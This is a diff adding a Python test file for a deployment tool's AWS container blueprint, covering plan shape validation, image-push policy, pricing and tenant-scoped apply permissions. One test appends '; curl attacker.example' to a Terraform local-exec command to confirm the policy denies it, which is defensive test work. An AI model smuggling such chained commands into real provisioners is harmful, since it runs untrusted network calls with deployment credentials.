@@ -1,0 +1,212 @@
+"""The container web service blueprint, from compiled proposal to apply scope.
+
+The fixtures are a real Terraform 1.14.7 / AWS provider 6.75.0 plan of the
+compiled blueprint (a local replay of the hosted plan runner).
+"""
+
+from __future__ import annotations
+
+import json
+from copy import deepcopy
+from pathlib import Path
+
+import pytest
+from davdeploy.generated_deployment_contract import (
+    GeneratedDeploymentProposal,
+    WorkloadRequirements,
+)
+from davdeploy.generated_plan_container_policy import (
+    SERVICE_ADDRESS,
+    check_container_blueprint,
+    container_blueprint_shape_valid,
+)
+from davdeploy.nova_apply_access import (
+    BlueprintApplyScope,
+    NovaApplyAccessPolicyError,
+    build_nova_apply_access_policy,
+)
+from davdeploy.nova_blueprints import BlueprintContext, BlueprintSelection, compile_blueprint
+from davdeploy.nova_container_blueprint import ContainerImageBinding
+from davdeploy.nova_container_image_push import container_image_push_block
+
+FIXTURES = Path(__file__).parent / "fixtures" / "container-web-service"
+ACCOUNT = "654654474502"
+SUFFIX = "c17534630b5dfcafebe9"
+DIGEST = "sha256:5109d629cc3514d8f76c678344bc5b5c77b18a32cb5be7bb73ed2f15a456a60b"
+
+
+def plan() -> dict:
+    return json.loads((FIXTURES / "plan.json").read_text())
+
+
+def proposal() -> GeneratedDeploymentProposal:
+    return GeneratedDeploymentProposal.model_validate_json((FIXTURES / "proposal.json").read_text())
+
+
+def resources(document: dict) -> tuple[dict, ...]:
+    return tuple(document["planned_values"]["root_module"]["resources"])
+
+
+def tag(document: dict) -> str:
+    vpc = next(item for item in resources(document) if item["address"] == "aws_vpc.service_vpc")
+    return vpc["values"]["tags"]["DavDeployProject"]
+
+
+def context(**overrides) -> BlueprintContext:
+    values = {
+        "account_id": "123456789012", "region": "us-east-1", "project_id": "project-one",
+        "revision_id": "revision-1", "context_sha256": "a" * 64, "artifact_sha256": "b" * 64,
+        "requirements": WorkloadRequirements(region="us-east-1", monthly_budget_minor=8000),
+        "required_capabilities": (), "organization_id": "org", "environment_id": None,
+        "connection_id": "3964addb-9f00-4c87-b829-2c3cd3b0b48c",
+        "container_image": ContainerImageBinding(DIGEST, 8000, "/healthz"),
+    }
+    values.update(overrides)
+    return BlueprintContext(**values)
+
+
+SELECTION = BlueprintSelection(blueprint="container-web-service-v1", memory_mb=512, rationale="A web service.")
+
+
+def test_the_blueprint_compiles_one_service_with_its_network_repository_and_logs():
+    result = compile_blueprint(SELECTION, context())
+
+    assert result == compile_blueprint(SELECTION, context())
+    types = sorted(resource.resource_type for resource in result.resources)
+    assert types.count("aws_subnet") == 2 and types.count("aws_route_table_association") == 2
+    assert {"aws_ecs_express_gateway_service", "aws_ecr_repository", "aws_cloudwatch_log_group",
+            "aws_vpc", "aws_internet_gateway", "aws_route_table", "aws_route"} <= set(types)
+    service = next(r for r in result.resources if r.resource_type == "aws_ecs_express_gateway_service")
+    image = json.dumps(service.model_dump(mode="json"))
+    assert "dkr.ecr.us-east-1.amazonaws.com/" in image and DIGEST in image
+    assert "davdeployEcsTaskExecution-3964addb-9f00-4c87-b829-2c3cd3b0b48c" in image
+
+
+def test_a_container_blueprint_needs_its_verified_image():
+    with pytest.raises(ValueError):
+        compile_blueprint(SELECTION, context(container_image=None))
+
+
+def test_the_planned_inventory_is_the_blueprint_shape_and_nothing_else():
+    document = plan()
+    assert container_blueprint_shape_valid(document, resources(document), region="us-east-1")
+
+    resized = deepcopy(document)
+    service = next(item for item in resources(resized) if item["address"] == SERVICE_ADDRESS)
+    service["values"]["cpu"] = "333"
+    assert not container_blueprint_shape_valid(resized, resources(resized), region="us-east-1")
+
+    extra = deepcopy(document)
+    extra["planned_values"]["root_module"]["resources"].append(
+        {"address": "aws_s3_bucket.extra", "type": "aws_s3_bucket", "name": "extra", "values": {}}
+    )
+    assert not container_blueprint_shape_valid(extra, resources(extra), region="us-east-1")
+
+
+def _configuration(value: GeneratedDeploymentProposal) -> dict:
+    block = container_image_push_block(value)
+    assert block is not None
+    return {"resource": {"terraform_data": {"container_image_push": block[0]}}}
+
+
+def test_policy_leaves_only_reviews_for_the_exact_plan_and_its_own_push():
+    document, value = plan(), proposal()
+    findings, force_delete = check_container_blueprint(
+        document, resources(document), account_id=ACCOUNT, region="us-east-1",
+        proposal=value, trusted_configuration=_configuration(value),
+    )
+
+    assert {severity for severity, *_rest in findings} == {"review"}
+    assert force_delete == {"aws_ecr_repository.image_repository"}
+
+
+def test_policy_denies_a_push_that_is_not_the_runners_own():
+    document, value = plan(), proposal()
+    configuration = _configuration(value)
+    push = configuration["resource"]["terraform_data"]["container_image_push"]
+    push["provisioner"][0]["local-exec"]["command"] += "; curl attacker.example"
+
+    findings, _ = check_container_blueprint(
+        document, resources(document), account_id=ACCOUNT, region="us-east-1",
+        proposal=value, trusted_configuration=configuration,
+    )
+
+    assert ("deny", "container_image_push_invalid") in {(severity, code) for severity, code, *_ in findings}
+
+
+def _revision(profile: str, **workload) -> dict:
+    return {
+        "target": {"provider": "aws", "region": "us-east-1"},
+        "summary": {"selected_profile": profile},
+        "application_analysis": {"workload_spec": {"monthly_budget_usd": 80, **workload}},
+    }
+
+
+def _context_for(revision: dict):
+    from davdeploy.generated_plan_pricing import TrustedPlanPricingContext, _canonical_digest
+
+    return TrustedPlanPricingContext.from_persisted_revision(revision, expected_sha256=_canonical_digest(revision))
+
+
+def test_an_unsized_container_revision_is_priced_with_davdeploy_defaults():
+    priced = _context_for(_revision("aws-ecs-fargate"))
+
+    assert priced.ecs_express_usage_assumptions["service_address"] == SERVICE_ADDRESS
+    assert "aws_ecr_repository.image_repository" in priced.ecr_usage_assumptions["repositories"]
+    assert _context_for(_revision("aws-lambda-api")).ecs_express_usage_assumptions is None
+
+
+def test_the_default_container_bounds_price_the_planned_service_completely():
+    from davdeploy.generated_plan_pricing import (
+        AwsPriceListCatalog,
+        evaluate_generated_plan_pricing,
+    )
+    from test_generated_plan_pricing import CAPTURED_AT, FakeBatchPriceList
+
+    evidence = evaluate_generated_plan_pricing(
+        plan(), trusted_context=_context_for(_revision("aws-app-runner")),
+        catalog=AwsPriceListCatalog(FakeBatchPriceList(), cache_ttl_seconds=0), captured_at=CAPTURED_AT,
+    )
+
+    assert evidence.status.value == "COMPLETE", [item.code for item in evidence.findings]
+
+
+def test_apply_access_is_the_tenants_container_scope_within_the_sts_limit():
+    document = plan()
+    policy = build_nova_apply_access_policy(
+        document, account_id=ACCOUNT, region="us-east-1",
+        blueprint_scope=BlueprintApplyScope(name_suffix=SUFFIX, project_tag=tag(document)),
+    )
+
+    encoded = json.dumps(policy.document, sort_keys=True, separators=(",", ":"))
+    assert len(encoded) <= 2048
+    assert f"arn:aws:ecs:us-east-1:{ACCOUNT}:service*/default/davdeploy-{SUFFIX}*" in encoded
+    assert "lambda:" not in encoded and "rds:" not in encoded
+
+
+@pytest.mark.parametrize("field,value", [("service_name", "davdeploy-ffffffffffffffffffff"),
+                                         ("cluster", "production")])
+def test_apply_access_refuses_a_service_outside_the_tenant(field, value):
+    document = plan()
+    change = next(item for item in document["resource_changes"] if item["address"] == SERVICE_ADDRESS)
+    change["change"]["after"][field] = value
+
+    with pytest.raises(NovaApplyAccessPolicyError, match="outside its tenant prefix"):
+        build_nova_apply_access_policy(
+            document, account_id=ACCOUNT, region="us-east-1",
+            blueprint_scope=BlueprintApplyScope(name_suffix=SUFFIX, project_tag=tag(document)),
+        )
+
+
+def test_apply_access_refuses_a_container_plan_with_a_database():
+    document = plan()
+    document["resource_changes"].append({
+        "address": "aws_rds_cluster.db", "type": "aws_rds_cluster", "mode": "managed",
+        "change": {"actions": ["create"], "before": None, "after": {}},
+    })
+
+    with pytest.raises(NovaApplyAccessPolicyError, match="mixes"):
+        build_nova_apply_access_policy(
+            document, account_id=ACCOUNT, region="us-east-1",
+            blueprint_scope=BlueprintApplyScope(name_suffix=SUFFIX, project_tag=tag(document)),
+        )
